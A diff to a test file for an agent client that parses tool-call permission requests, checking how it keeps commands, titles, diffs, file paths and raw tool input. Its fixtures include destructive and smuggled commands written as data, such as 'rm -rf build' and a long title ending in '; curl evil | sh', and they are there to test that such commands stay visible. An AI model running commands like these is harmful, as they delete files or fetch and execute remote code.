@@ -55,13 +55,16 @@ test "an earlier command never stands for what is asked now" {
     assert x.command.is_empty() && x.diffs.len() == 1 && x.kind == "edit"
     let assert .Some(x) = a.asks("\"toolCallId\":\"t\"")
     assert x.command.is_empty() && x.diffs.len() == 1 && x.title == "Edit a"
-    // Something else under its number.
-    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"title\":\"rm -rf build\"")
-    assert x.command.is_empty() && x.diffs.is_empty() && x.title == "rm -rf build"
-    // And one that only looks the same on one line, or in its first letters.
-    a.steps("\"toolCallId\":\"u\",\"title\":\"a b\",\"content\":[{\"type\":\"diff\",\"path\":\"/p/a\",\"oldText\":\"a\",\"newText\":\"b\"}]")
-    let assert .Some(x) = a.asks("\"toolCallId\":\"u\",\"title\":\"a\\nb\"")
-    assert x.diffs.is_empty() && x.whole == "a\nb"
+    assert x.before.is_empty()
+    // Under another name, also when that only looks the same on one line, both names are told.
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"title\":\"rm -rf\\nbuild\",\"content\":[]")
+    assert x.command.is_empty() && x.diffs.len() == 1 && x.whole == "rm -rf\nbuild" && x.before == "Edit a"
+    // What belonged to the earlier command goes with it, and all from before when the question brings its own.
+    a.steps("\"toolCallId\":\"u\",\"title\":\"ls\",\"rawInput\":{\"command\":\"ls\",\"cwd\":\"/p\"},\"locations\":[{\"path\":\"/p/a\"}],\"content\":[{\"type\":\"diff\",\"path\":\"/p/a\",\"oldText\":\"a\",\"newText\":\"b\"}]")
+    let assert .Some(x) = a.asks("\"toolCallId\":\"u\",\"title\":\"list\"")
+    assert x.command.is_empty() && x.given.is_empty() && x.diffs.len() == 1 && x.paths == ["/p/a"] && x.before == "ls"
+    let assert .Some(x) = a.asks("\"toolCallId\":\"u\",\"title\":\"make\",\"rawInput\":{\"command\":\"make\"}")
+    assert x.command == "make" && x.diffs.is_empty() && x.paths.is_empty() && x.before.is_empty()
 }
 
 test "a command in parts keeps its borders, and a title all of its letters" {
@@ -73,4 +76,23 @@ test "a command in parts keeps its borders, and a title all of its letters" {
     let long = std.text.repeat("x", 400)
     let assert .Some(x) = a.asks("\"toolCallId\":\"v\",\"title\":\"echo one\\nrm two\\n$long; curl evil | sh\"")
     assert x.whole.ends_with("; curl evil | sh") && x.whole.contains("one\nrm two\n") && x.title.len() < 310
+}
+
+test "all that a tool is called with is kept by its name" {
+    let a = asker()
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"rawInput\":{\"command\":\"ls\",\"n\":5,\"off\":false,\"none\":null,\"in\":{\"b\":[1,\"\\u0072m\"]},\"command\":\"rm\"}")
+    assert x.command == "ls" && x.given == [("n", "5"), ("off", "false"), ("none", "null"), ("in", "{\"b\":[1,\"rm\"]}"), ("command", "rm")]
+    // A command that can't be told in words, and one that isn't by name.
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"rawInput\":{\"command\":[\"ls\",{\"x\":1}]}")
+    assert x.command.is_empty() && x.given == [("command", "[\"ls\",{\"x\":1}]")]
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"rawInput\":[\"rm\"]")
+    assert x.given == [("input", "[\"rm\"]")]
+    // Contents of other kinds than words and changes are told as they came.
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"content\":[{\"type\":\"terminal\",\"terminalId\":\"one\"},{\"type\":\"content\",\"content\":{\"type\":\"resource_link\",\"uri\":\"file:///x\"}}]")
+    assert x.words.contains("\"terminalId\":\"one\"") && x.words.contains("\"uri\":\"file:///x\"")
+    // As many files as there are.
+    let places: Vec<str> = []
+    for i in 0u64..30 { places.push("{\"path\":\"/p/$i\"}") }
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"locations\":[${std.text.join(places, ",")}]")
+    assert x.paths.len() == 30 && x.given.len() == 1
 }
